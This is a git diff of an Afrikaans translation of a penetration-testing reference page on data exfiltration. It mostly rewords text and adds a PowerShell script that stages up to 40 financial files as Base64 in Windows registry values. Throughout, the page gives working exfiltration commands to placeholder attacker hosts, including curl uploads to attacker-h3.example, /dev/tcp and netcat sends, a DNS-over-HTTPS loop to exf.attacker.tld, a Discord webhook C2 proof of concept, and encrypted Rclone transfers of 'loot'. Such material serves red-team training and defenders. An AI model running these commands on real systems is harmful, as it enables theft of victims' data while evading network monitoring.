@@ -1,19 +1,19 @@
-# Exfiltration
+# <span class="translation-source-anchor" id="exfiltration"></span>Eksfiltrasie
 
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> Vir ’n end-tot-end-voorbeeld van hoe om buit in `C:\Users\Public` te stoor en dit met Rclone te eksfiltreer om wettige rugsteun na te boots, raadpleeg die werkvloei hieronder.
+> Vir ’n end-tot-end-voorbeeld van hoe om buit in `C:\Users\Public` te stoor en dit met Rclone te eksfiltreer om wettige rugsteun na te boots, hersien die werkvloei hieronder.
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## Domeine wat algemeen gewitlys word om inligting te eksfiltreer
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>Domeine wat dikwels gewitlys word om inligting te eksfiltreer
 
-Besoek [https://lots-project.com/](https://lots-project.com/) om domeine te vind wat algemeen gewitlys word en misbruik kan word
+Gaan na [https://lots-project.com/](https://lots-project.com/) om domeine te vind wat dikwels gewitlys word en misbruik kan word
 
-## Kopieer&Plak Base64
+## <span class="translation-source-anchor" id="copypaste-base64"></span>Kopieer\&Plak Base64
 
 **Linux**
 
@@ -57,7 +57,7 @@ Start-BitsTransfer -Source $url -Destination $output
 Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 ```
 
-### Laai lêers op
+### <span class="translation-source-anchor" id="upload-files"></span>Laai lêers op
 
 - [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
 - [**SimpleHttpServer wat GET- en POST-versoeke druk (ook opskrifte)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
@@ -76,7 +76,7 @@ curl -X POST http://HOST/upload -H -F 'files=@file.txt'
 # curl -X POST http://HOST/upload -H -F 'files=@file.txt' -u hello:world
 ```
 
-### **HTTPS-bediener**
+### <span class="translation-source-anchor" id="https-server"></span>**HTTPS-bediener**
 
 ```python
 # from https://gist.github.com/dergachev/7028596
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-As die egress-kontroles ingestel is om klassieke **TCP/443**-inspeksie te doen, maar **UDP/443** toelaat, kan die afdwinging van **HTTP/3** die oordrag na **QUIC** verskuif in plaas van TLS-over-TCP. Die aanvaller se eindpunt benodig inheemse HTTP/3-ondersteuning (byvoorbeeld ’n reverse proxy of oplaai-eindpunt wat reeds `Alt-Svc: h3` adverteer).
+As uitgaande verkeersbeheer ingestel is om klassieke **TCP/443**-inspeksie toe te pas, maar **UDP/443** toelaatbaar behandel, kan die afdwing van **HTTP/3** die oordrag na **QUIC** verskuif in plaas van TLS-oor-TCP. Die aanvaller se eindpunt benodig inheemse HTTP/3-ondersteuning (byvoorbeeld ’n omgekeerde instaanbediener of oplaaieindpunt wat reeds `Alt-Svc: h3` adverteer).
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,11 +135,11 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-’n Navorsingsartikel uit 2025 (QUIC-Exfil) het bevind dat QUIC se geënkripteerde opskrifte en dinamiese adresveranderings opsporing van data-uitvoer op firewallvlak moeiliker kan maak as TLS- of DNS-gebaseerde kanale, en het ’n server-preferred-address-metode gedemonstreer wat data-uitvoer as migrasie van ’n bedienerkantverbinding vermom.<sup>[[9]](#references)</sup>
+’n Navorsingsartikel uit 2025 (QUIC-Exfil) het bevind dat QUIC se geënkripteerde opskrifte en dinamiese adresveranderings opsporing van data-uitvoer op brandmuurvlak moeiliker kan maak as TLS- of DNS-gebaseerde kanale, en het ’n metode met ’n bediener-voorkeuradres gedemonstreer wat data-uitvoer as ’n migrasie van ’n bedienerkantverbinding vermom.<sup>[[9]](#references)</sup>
 
-### Vooraf ondertekende / gedelegeerde oplaaie na objekberging
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>Vooraf ondertekende / gedelegeerde oplaaie na objekberging
 
-Wanneer jy ’n kortlewende **signed URL** kan skep of bekom, het die slagoffer net ’n gewone HTTPS-kliënt nodig. Dit vermy die installering van cloud-SDK’s of langlewende geloofsbriewe op die gasheer.<sup>[[8]](#references)</sup> Dit kan ook by gewone objekbergingverkeer inskakel.
+Wanneer jy ’n kortlewende **getekende URL** kan skep of bekom, benodig die slagoffer slegs ’n gewone HTTPS-kliënt. Dit vermy die installering van wolk-SDK’s of langlewende geloofsbriewe op die gasheer.<sup>[[8]](#references)</sup> Dit kan ook inskakel by algemene objekbergingsverkeer.
 
 **Linux / macOS (AWS S3 vooraf ondertekende `PUT`)**
 
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell (AWS S3 pre-signed `PUT`)**
+**Windows PowerShell (AWS S3 vooraf ondertekende `PUT`)**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -157,7 +157,7 @@ Invoke-WebRequest -Method Put -InFile .\loot.7z `
   -Uri $presignedUrl
 ```
 
-**Azure Blob SAS URL**
+**Azure Blob SAS-URL**
 
 ```bash
 curl -X PUT --data-binary @loot.7z \
@@ -166,15 +166,15 @@ curl -X PUT --data-binary @loot.7z \
   'https://acct.blob.core.windows.net/container/loot.7z?<sas>'
 ```
 
-Notes:
-- Pre-signed URLs / SAS tokens beperk gewoonlik die **path**, **HTTP method** en **expiration**.<sup>[[8]](#references)[[10]](#references)</sup>
+Notas:
+- Vooraf-ondertekende URL's / SAS-tokens beperk gewoonlik die **pad**, **HTTP-metode** en **vervaltyd**.<sup>[[8]](#references)[[10]](#references)</sup>
 - Vir Azure Blob `Put Blob` is `x-ms-blob-type: BlockBlob` verpligtend.<sup>[[10]](#references)</sup>
-- Hierdie patroon werk goed met `curl`, `Invoke-WebRequest` of enige pasgemaakte implant wat ’n rou HTTPS `PUT` kan uitvoer.
+- Hierdie patroon werk goed met `curl`, `Invoke-WebRequest` of enige pasgemaakte implantaat wat 'n rou HTTPS-`PUT` kan uitvoer.
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) is ’n plaasvervanger vir `python3 -m http.server` wat uit ’n enkele binary bestaan.<sup>[[4]](#references)</sup>
-Dit ondersteun upload, download, WebDAV, SFTP, SMB, TLS, authentication, share links en OOB collaboration-features (DNS, SMTP, NTLM hash capture).<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) is 'n enkelbinêre plaasvervanger vir `python3 -m http.server`.<sup>[[4]](#references)</sup>
+Dit ondersteun oplaai, aflaai, WebDAV, SFTP, SMB, TLS, verifikasie, deel-skakels en OOB-samewerkingsfunksies (DNS, SMTP, NTLM-hashvaslegging).<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,16 +205,16 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## Webhooks (Discord/Slack/Teams) for C2 & Data Exfiltration
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>Webhooks (Discord/Slack/Teams) vir C2 en data-eksfiltrasie
 
-Webhooks is skryfalleen-HTTPS-eindpunte wat JSON en opsionele lêeronderdele aanvaar. Hulle word gewoonlik by vertroude SaaS-domeine toegelaat en vereis geen OAuth/API-sleutels nie, wat hulle nuttig maak vir beaconing en exfiltration met min wrywing.<sup>[[5]](#references)[[6]](#references)</sup>
+Webhooks is HTTPS-eindpunte wat slegs skryf, JSON en opsionele lêeronderdele aanvaar. Hulle word algemeen op vertroude SaaS-domeine toegelaat en vereis geen OAuth/API-sleutels nie, wat hulle nuttig maak vir seinering en eksfiltrasie met min wrywing.<sup>[[5]](#references)[[6]](#references)</sup>
 
 Sleutelidees:
-- Endpoint: Discord gebruik https://discord.com/api/webhooks/<id>/<token>
-- POST multipart/form-data met ’n onderdeel genaamd payload_json wat {"content":"..."} bevat, en opsionele lêeronderdele genaamd file.
-- Operator-luspatroon: periodieke beacon -> directory recon -> geteikende file exfil -> recon-dump -> slaap. HTTP 204 NoContent/200 OK bevestig aflewering.
+- Eindpunt: Discord gebruik https://discord.com/api/webhooks/<id>/<token>
+- POST multipart/form-data met ’n onderdeel genaamd payload_json wat {"content":"..."} bevat, en opsionele lêeronderdeel(dele) genaamd file.
+- Operateur-luspatroon: periodieke seinering -> gidsverkenning -> geteikende lêereksfiltrasie -> verkenningsstorting -> slaap. HTTP 204 NoContent/200 OK bevestig aflewering.
 
-PowerShell PoC (Discord):
+PowerShell-PoC (Discord):
 
 ```powershell
 # 1) Configure webhook and optional target file
@@ -286,32 +286,56 @@ while ($true) {
 
 Notas:
 - Soortgelyke patrone geld vir ander samewerkingsplatforms (Slack/Teams) wat hul inkomende webhooks gebruik; pas die URL en JSON-skema dienooreenkomstig aan.
-- Vir DFIR van Discord Desktop-kasartefakte en herstel van webhooks/API, sien die verwante bladsy hieronder.<sup>[[7]](#references)</sup>
+- Sien die verwante bladsy hieronder vir DFIR van Discord Desktop-kasartefakte en herstel van webhooks/API.<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## Registerartefakte as 'n terugvoerkanaal
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Registerartefakte as ’n terugkeerkanaal
 
-Wanneer kode reeds in 'n build- of dokumentasiewerker uitgevoer word en by 'n pakketregister kan aanmeld, kan die register self 'n terugvoerkanaal wees. In die GemStuffer-voorbeelde het een payload 'n **nuwe gem** met opgehaalde responslêers gebou en probeer om dit deur RubyGems se `/api/v1/gems` te stoot; 'n ander een het die opgehaalde respons in `README.md` geskryf, sy `.yardopts`-laaier verwyder en probeer om 'n **nuwe weergawe van dieselfde gem** te publiseer. Dit verskil van 'n haakplek tydens installasie en vereis 'n geldige publikasiebewys en uitgaande toegang tot die register.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+Wanneer kode reeds in ’n bou- of dokumentasiewerker uitgevoer word en by ’n pakketregister kan aanmeld, kan die register self ’n terugkeerkanaal wees. In die GemStuffer-voorbeelde het een loonvrag ’n **nuwe gem** met opgehaalde responslêers gebou en probeer om dit deur RubyGems se `/api/v1/gems` te stoot; ’n ander het die opgehaalde respons in `README.md` geskryf, sy `.yardopts`-laaier verwyder en probeer om ’n **nuwe weergawe van dieselfde gem** te publiseer. Dit verskil van ’n installasietyd-haak en vereis ’n geldige publiseerbewys en uitgaande toegang tot die register.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-'n Tweede variant het die register se **webhook-konfigurasie as berging** gebruik, nie as 'n uitgaande terugbel nie. Dit het 'n respons met zlib saamgepers, dit met URL-veilige Base64 geënkodeer, opvulling verwyder en dit in genommerde URL-segmente van hoogstens 220 karakters verdeel. Met 'n sleutel wat webhooks mag bestuur, aanvaar `POST /api/v1/web_hooks` `gem_name` en `url`; `GET /api/v1/web_hooks.json` lys die gestoorde URL's vir daardie rekening. Genommerde segmente plus 'n eindmerker stel 'n gemagtigde leser in staat om die data te rekonstrueer. Die voorbeeld se `example.com`-gasheer was slegs 'n plekhouer in die gestoorde waarde, nie bewys van 'n werkende C2-eindpunt of suksesvolle aflewering nie.<sup>[[13]](#references)[[14]](#references)</sup>
+’n Tweede variant het die register se **webhook-opstelling as berging** gebruik, nie as ’n uitgaande terugroep nie. Dit het ’n respons met zlib saamgepers, dit met URL-veilige Base64 geënkodeer, die opvulling verwyder en dit in genommerde URL-segmente van hoogstens 220 karakters verdeel. Met ’n sleutel wat toegelaat word om webhooks te bestuur, aanvaar `POST /api/v1/web_hooks` die velde `gem_name` en `url`; `GET /api/v1/web_hooks.json` lys die gestoorde URL’s vir daardie rekening. Genommerde segmente plus ’n eindmerker stel ’n gemagtigde leser in staat om die data te herkonstrueer. Die voorbeeld se `example.com`-gasheer was slegs ’n plekhouer binne die gestoorde waarde, nie bewys van ’n werkende C2-eindpunt of suksesvolle aflewering nie.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-Vir die aanvanklike [YARD `.yardopts` execution path](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds) is die registry-kanaal slegs ’n moontlikheid ná uitvoering. ’n Suksesvolle `POST` of later leesbare artefak moet afsonderlik waargeneem word; die aangehaalde voorbeelde toon hoofsaaklik pogings tot publikasie en registrasie.<sup>[[12]](#references)[[13]](#references)</sup>
+Vir die aanvanklike [YARD `.yardopts`-uitvoeringspad](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds) is die registerkanaal slegs ’n moontlikheid ná uitvoering. ’n Suksesvolle `POST` of ’n artefak wat later leesbaar is, moet afsonderlik waargeneem word; die aangehaalde voorbeelde toon hoofsaaklik pogings tot publisering en registrasie.<sup>[[12]](#references)[[13]](#references)</sup>
 
-## Rclone (cloud-/object-storage-exfiltration)
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>Windows-registerwaardes vir voorbereiding en terugsending
 
-Moderne operateurs **stoor buit dikwels eers plaaslik** en gebruik dan [Rclone](https://rclone.org/) om die oordrag soos ’n normale rugsteun- of sinchroniseringstaak te laat lyk. ’n Praktiese patroon is:
+Met kode-uitvoering op ’n Windows-gasheer en toestemming om ’n HKLM-sleutel te skryf, kan lêerinhoud in `REG_SZ`-waardes voorberei word in plaas van in afsonderlike lêers. In die gerapporteerde werkvloei het PowerShell tot 40 lêers volgens uitbreiding en grootte gekies, dit Base64-geënkodeer en elke oorspronklike pad en geënkodeerde inhoud in ’n genommerde waarde onder `HKLM:\SOFTWARE` gestoor. Dit het ook ’n telwaarde geskryf. Dit is **plaaslike voorbereiding**, nie eksfiltrasie deur die register self nie; die verslag beskryf afsonderlike SMB-kopieë en ’n HTTP-oplaai.<sup>[[15]](#references)</sup>
 
-1. ’n Normale remote (`s3`, `webdav`, `drive`, `mega`, ...)
+Dieselfde verslag beskryf ’n afsonderlike poging met rugsteunaanmeldbewyse wat via DCOM/CIM uitgevoer is en Remote Registry gebruik het om resultate van `HKLM\SOFTWARE\VC31` terug te stuur. Die uitkoms daarvan was onbekend. Die verkorte voorbeeld hieronder illustreer die patroon om finansiële lêers voor te berei, nie daardie vroeëre terugsendingsroete nie.<sup>[[15]](#references)</sup>
+
+```powershell
+$files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
+    $_.Length -gt 0 -and $_.Length -lt 700KB -and
+    $_.Extension -match '\.(txt|csv|xls|xlsx|pdf|docx)$'
+} | Select-Object -First 40
+$n = 0
+foreach ($f in $files) {
+    $n++
+    $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($f.FullName))
+    if ($b64.Length -lt 900000) {
+        New-ItemProperty -Path HKLM:\SOFTWARE -Name ('FIN{0:D3}' -f $n) -Value ($f.FullName + '|' + $b64) -PropertyType String -Force | Out-Null
+    }
+}
+New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
+```
+
+Die waardename is arbitrêr. In hierdie patroon neem die teller toe **voordat** die gekodeerde-grootte-kontrole uitgevoer word. Die gerapporteerde skrip het ook skryffoute onderdruk. `FINCOUNT` teken dus lêers aan wat oorweeg is, nie noodwendig waardes wat geskryf is nie; kontroleer watter waardes werklik bestaan.<sup>[[15]](#references)</sup> Sien [Impacket WMI-uitsetherwinning](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval) vir ’n ander terugkeerpad.
+
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (eksfiltrasie na wolk-/objekberging)
+
+Moderne aanvallers **stoor buit dikwels eers plaaslik** en gebruik dan [Rclone](https://rclone.org/) om die oordrag soos ’n gewone rugsteun- of sinkroniseringstaak te laat lyk. ’n Praktiese patroon is:
+
+1. ’n Gewone remote (`s3`, `webdav`, `drive`, `mega`, ...)
 2. ’n `crypt`-omhulsel sodat **inhoud en lêername aan die kliëntkant geënkripteer word**
-3. ’n Opsionele `chunker`-omhulsel as die verskaffer beperkings op objekgroottes toepas, of as jy kleiner oplaaieenhede wil hê.
+3. ’n Opsionele `chunker`-omhulsel as die verskaffer objekgroottebeperkings afdwing of jy kleiner oplaai-eenhede wil hê
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -330,10 +354,10 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 ```
 
 Notas:
-- `crypt` kan beide lêerinhoud en -name enkripteer.<sup>[[3]](#references)</sup>
-- `chunker` verdeel groot lêers deursigtig en stel hulle weer saam wanneer dit afgelaai word.<sup>[[11]](#references)</sup>
-- `rclone.conf` stoor `crypt`-geheime in ’n **verdoeselde** vorm, nie as sterk beskerming van data in rus nie.<sup>[[3]](#references)</sup> Vir kortstondige bewerkings, verkies ’n toegewyde tydelike konfigurasie en verwyder dit daarna. As jy dit langer moet behou, verkies geënkripteerde konfigurasiehantering (`RCLONE_CONFIG_PASS` / `--password-command`) bo ’n onverwerkte `rclone.conf` op skyf.<sup>[[11]](#references)</sup>
-- As die teiken reeds met **OneDrive**, **Google Drive** of **Dropbox** sinkroniseer, kan die kopiëring van buit na die gesinkroniseerde gids meelif op ’n reeds goedgekeurde kliënt, eerder as om ’n nuwe oordragbinêre lêer neer te sit.
+- `crypt` kan sowel lêerinhoud as -name enkripteer.<sup>[[3]](#references)</sup>
+- `chunker` verdeel groot lêers deursigtig in stukke en stel hulle weer saam wanneer dit afgelaai word.<sup>[[11]](#references)</sup>
+- `rclone.conf` stoor `crypt`-geheime in ’n **verduisterde** vorm, nie as sterk beskerming van data in rus nie.<sup>[[3]](#references)</sup> Vir kortstondige bedrywighede, verkies ’n toegewyde tydelike konfigurasie en verwyder dit daarna. As jy dit langer moet hou, verkies geënkripteerde konfigurasiehantering (`RCLONE_CONFIG_PASS` / `--password-command`) bo om ’n gewone `rclone.conf` op skyf te laat staan.<sup>[[11]](#references)</sup>
+- As die teiken reeds **OneDrive**, **Google Drive** of **Dropbox** sinkroniseer, kan die kopiëring van buit na die gesinkroniseerde gids inskakel by ’n reeds goedgekeurde kliënt, pleks daarvan om ’n nuwe oordragbinêre lêer te plaas.
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -341,21 +365,21 @@ Notas:
 
 ## FTP
 
-### FTP-bediener (python)
+### <span class="translation-source-anchor" id="ftp-server-python"></span>FTP-bediener (python)
 
 ```bash
 pip3 install pyftpdlib
 python3 -m pyftpdlib -p 21
 ```
 
-### FTP-bediener (NodeJS)
+### <span class="translation-source-anchor" id="ftp-server-nodejs"></span>FTP-bediener (NodeJS)
 
 ```
 sudo npm install -g ftp-srv --save
 ftp-srv ftp://0.0.0.0:9876 --root /tmp
 ```
 
-### FTP-bediener (pure-ftp)
+### <span class="translation-source-anchor" id="ftp-server-pure-ftp"></span>FTP-bediener (pure-ftp)
 
 ```bash
 apt-get update && apt-get install pure-ftp
@@ -375,7 +399,7 @@ chown -R ftpuser:ftpgroup /ftphome/
 /etc/init.d/pure-ftpd restart
 ```
 
-### **Windows**-kliënt
+### <span class="translation-source-anchor" id="windows-client"></span>**Windows**-kliënt
 
 ```bash
 #Work well with python. With pure-ftp use fusr:ftp
@@ -399,7 +423,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-Of skep ’n smb share **met samba**:
+Of skep ’n SMB-deel **met Samba**:
 
 ```bash
 apt-get install samba
@@ -427,7 +451,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-[goshs](https://github.com/patrickhener/goshs) is ’n enkelbinêre alternatief wat lêers oor SMB aanbied en NTLM-hashes van kliënte wat koppel, vaslê.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) is ’n enkelbinêre alternatief wat lêers oor SMB bedien en NTLM-hashes van kliënte wat verbind vaslê.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -447,7 +471,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-As die slagoffer SSH het, kan die aanvaller ’n gids vanaf die slagoffer op die aanvaller se stelsel mount.
+As die slagoffer SSH het, kan die aanvaller ’n gids vanaf die slagoffer op die aanvaller se stelsel monteer.
 
 ```bash
 sudo apt-get install sshfs
@@ -464,14 +488,14 @@ nc -vn <IP> 4444 < exfil_file
 
 ## /dev/tcp
 
-### Laai lêer van slagoffer af
+### <span class="translation-source-anchor" id="download-file-from-victim"></span>Laai lêer van slagoffer af
 
 ```bash
 nc -lvnp 80 > file #Inside attacker
 cat /path/file > /dev/tcp/10.10.10.10/80 #Inside victim
 ```
 
-### Laai ’n lêer na die slagoffer op
+### <span class="translation-source-anchor" id="upload-file-to-victim"></span>Laai lêer na slagoffer op
 
 ```bash
 nc -w5 -lvnp 80 < file_to_send.txt # Inside attacker
@@ -480,7 +504,7 @@ exec 6< /dev/tcp/10.10.10.10/4444
 cat <&6 > file.txt
 ```
 
-danksy **@BinaryShadow\_**
+dankie aan **@BinaryShadow\_**
 
 ## **ICMP**
 
@@ -502,9 +526,9 @@ def process_packet(pkt):
 sniff(iface="tun0", prn=process_packet)
 ```
 
-## DNS over HTTPS (DoH)
+## <span class="translation-source-anchor" id="dns-over-https-doh"></span>DNS oor HTTPS (DoH)
 
-As klassieke UDP/53 DNS raserig is of geblokkeer word, maar uitgaande HTTPS breedweg toegelaat word, kan die gebruiklike DNS-label-exfiltration-patroon in **DoH**-versoeke aan ’n publieke resolver verpak word. Hou elke label ver onder die DNS-limiet van 63 grepe en gebruik ’n DNS-veilige alfabet soos Base32.
+As klassieke UDP/53-DNS raserig is of geblokkeer word, maar uitgaande HTTPS oor die algemeen toegelaat word, kan die gewone DNS-etiket-eksfiltrasiepatroon in **DoH**-versoeke na ’n openbare resolver verpak word. Hou elke etiket ruim onder die DNS-limiet van 63 grepe en gebruik ’n DNS-veilige alfabet soos Base32.
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -517,13 +541,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-Op die gesaghebbende DNS-bediener vir `exf.attacker.tld`, sorteer die navrae volgens die numeriese voorvoegsel en rekonstrueer die Base32-stroom. Dit hou die vervoer binne HTTPS na die resolver, in plaas van klassieke UDP/53 DNS.<sup>[[2]](#references)</sup>
+Op die gesaghebbende DNS-bediener vir `exf.attacker.tld`, sorteer die navrae volgens die numeriese voorvoegsel en rekonstrueer die Base32-stroom. Dit hou die vervoer binne HTTPS na die resolver, eerder as klassieke UDP/53-DNS.<sup>[[2]](#references)</sup>
 
 Vir volledige tweerigting-DNS-tonnelgereedskap (`iodine`, `dnscat2`, ens.), kyk na [die tonnelbladsy](tunneling-and-port-forwarding.md).
 
 ## **SMTP**
 
-As jy data na ’n SMTP-bediener kan stuur, kan jy met python ’n SMTP-bediener skep om die data te ontvang:
+As jy data na ’n SMTP-bediener kan stuur, kan jy ’n SMTP skep om die data met Python te ontvang:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -531,15 +555,15 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) kan vinnig ’n SMTP-bediener opstel om e-pos-terugroepe tydens OOB-exfiltrasiescenario’s op te vang.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) kan vinnig ’n SMTP-bediener opstel om e-pos-terugroepe tydens OOB-eksfiltrasiescenario’s op te vang.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-Ontvange e-posse en callbacks word direk in die terminale afvoer vertoon.
-Kan met die DNS-callback-bediener gekombineer word vir volledige OOB-dekking:
+Ontvange e-posse en terugroepe word direk in die terminaaluitset vertoon.
+Kan met die DNS-terugroepbediener gekombineer word vir volledige OOB-dekking:
 
 ```bash
 # DNS + SMTP combined
@@ -550,7 +574,7 @@ goshs -dns -dns-ip 10.10.10.10 -smtp -smtp-domain [REDACTED]
 
 By verstek in XP en 2003 (in ander moet dit uitdruklik tydens installasie bygevoeg word)
 
-In Kali, **begin TFTP-bediener**:
+In Kali, **begin die TFTP-bediener**:
 
 ```bash
 #I didn't get this options working and I prefer the python option
@@ -566,7 +590,7 @@ pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-In **victim**, koppel aan die Kali-bediener:
+Koppel in **victim** aan die Kali-bediener:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -574,7 +598,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-Laai ’n lêer af met ’n PHP-oneliner:
+Laai 'n lêer af met 'n PHP-eenreël-opdrag:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -622,7 +646,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-Die `debug.exe`-program laat jou nie net binaries inspekteer nie, maar kan dit ook **uit heksadesimale data herbou**. Dit beteken dat `debug.exe` die binêre lêer kan genereer as jy die heksadesimale data daarvan verskaf. Dit is egter belangrik om daarop te let dat debug.exe beperk is tot die samestelling van lêers van tot 64 kb.<sup>[[1]](#references)</sup>
+Die program `debug.exe` laat nie net inspeksie van binêre lêers toe nie, maar het ook die **vermoë om hulle uit heksadesimale data te herbou**. Dit beteken dat `debug.exe` die binêre lêer kan genereer deur heksadesimale data van ’n binêre lêer te verskaf. Dit is egter belangrik om daarop te let dat debug.exe ’n **beperking het en slegs lêers tot 64 kb groot kan saamstel**.<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -630,7 +654,7 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-Kopieer-plak dan die teks in die windows-shell, en ’n lêer met die naam nc.exe sal geskep word.
+Dan kopieer en plak die teks in die windows-shell, en ’n lêer met die naam nc.exe sal geskep word.
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
@@ -638,15 +662,16 @@ Kopieer-plak dan die teks in die windows-shell, en ’n lêer met die naam nc.ex
 - [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
 - [3] [Rclone `crypt`-backend](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
-- [5] [Discord as ’n C2 en die kasbewyse wat agterbly](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
-- [6] [Discord Webhooks – Voer Webhook uit](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite (kasontleder)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [Laai objekte op met vooraf ondertekende URL’s - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: Benut QUIC se Server Preferred Address-funksie om data-eksfiltrasie-aanvalle uit te voer](https://arxiv.org/abs/2505.05292)
-- [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
+- [5] [Discord as ’n C2 en die kasbewyse wat agtergelaat is](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
+- [6] [Discord-webhooks – Voer webhook uit](https://discord.com/developers/docs/resources/webhook#execute-webhook)
+- [7] [Discord-forensiese suite (kasontleder)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [Laai voorwerpe op met voorafondertekende URL’s - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: Ontginning van QUIC se Server Preferred Address-funksie om data-eksfiltrasieaanvalle uit te voer](https://arxiv.org/abs/2505.05292)
+- [10] [Plaas Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
 - [11] [Rclone-dokumentasie](https://rclone.org/docs/#configuration-encryption)
 - [12] [RubyHack – Ondersoek van RubyGems en RubyDoc](https://www.rubyhack.ai/)
-- [13] [JFrog Security Research – GemStuffer-analise](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
-- [14] [RubyGems.org API – gem- en webhook-metodes](https://guides.rubygems.org/rubygems-org-api/)
+- [13] [JFrog Security Research – Ontleding van GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [14] [RubyGems.org API – Gem- en webhook-metodes](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 3AM tref Europese skole](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
 
 {{#include ../banners/hacktricks-training.md}}
